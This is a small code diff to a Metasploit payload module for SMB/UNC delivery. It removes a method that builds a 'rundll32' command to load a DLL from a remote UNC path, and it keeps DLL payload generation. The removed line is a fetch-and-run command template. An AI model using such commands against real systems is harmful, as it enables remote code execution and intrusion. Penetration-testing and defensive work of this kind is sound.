@@ -30,10 +30,6 @@ module MetasploitModule
     445 # UNC paths for SMB services *must* be 445
   end
 
-  def generate_fetch_commands(**_)
-    "rundll32 #{unc},0"
-  end
-
   # Generate a DLL instead of an EXE.
   alias generate_payload_exe generate_payload_dll
 end
